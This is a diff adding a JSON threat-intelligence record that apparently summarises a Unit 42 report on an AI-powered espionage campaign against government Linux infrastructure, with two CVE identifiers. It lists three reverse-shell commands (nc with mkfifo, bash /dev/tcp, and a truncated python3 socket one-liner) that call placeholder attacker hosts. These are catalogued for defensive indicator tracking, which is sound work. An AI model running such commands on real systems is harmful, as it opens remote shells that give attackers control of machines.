@@ -1,0 +1,39 @@
+{
+ "id": "2026-10-15-unit42-ai-powered-espionage-campaign-targets-government-linux",
+ "source": "unit42",
+ "sourceName": "Palo Alto Networks Unit 42",
+ "title": "AI-Powered Espionage Campaign Targets Government Linux Infrastructure",
+ "url": "https://unit42.paloaltonetworks.com/ai-campaign-targets-linux-infrastructure/",
+ "published": "2026-10-15",
+ "summary": "Our analysis an AI-powered espionage campaign targeting government Linux infrastructure with custom malware, web shells, and advanced credential theft.",
+ "techniques": [],
+ "cves": [
+  "CVE-2025-55182",
+  "CVE-2021-4034"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | bash -i 2>&1 | nc <C2> <port> >/tmp/f",
+   "program": "rm",
+   "section": "In-Memory Reverse Shells"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "bash -i >& /dev/tcp/[IP]/[PORT] 0>&1",
+   "program": "bash",
+   "section": "In-Memory Reverse Shells"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "python3 -c \"import socket,subprocess,os; s=socket.socket(...); s.connect(('[IP]',[PORT])); os.dup2(...); subprocess.call(['/bin/bash','-i'])\")",
+   "program": "python3",
+   "truncated": true,
+   "section": "In-Memory Reverse Shells"
+  }
+ ]
+}
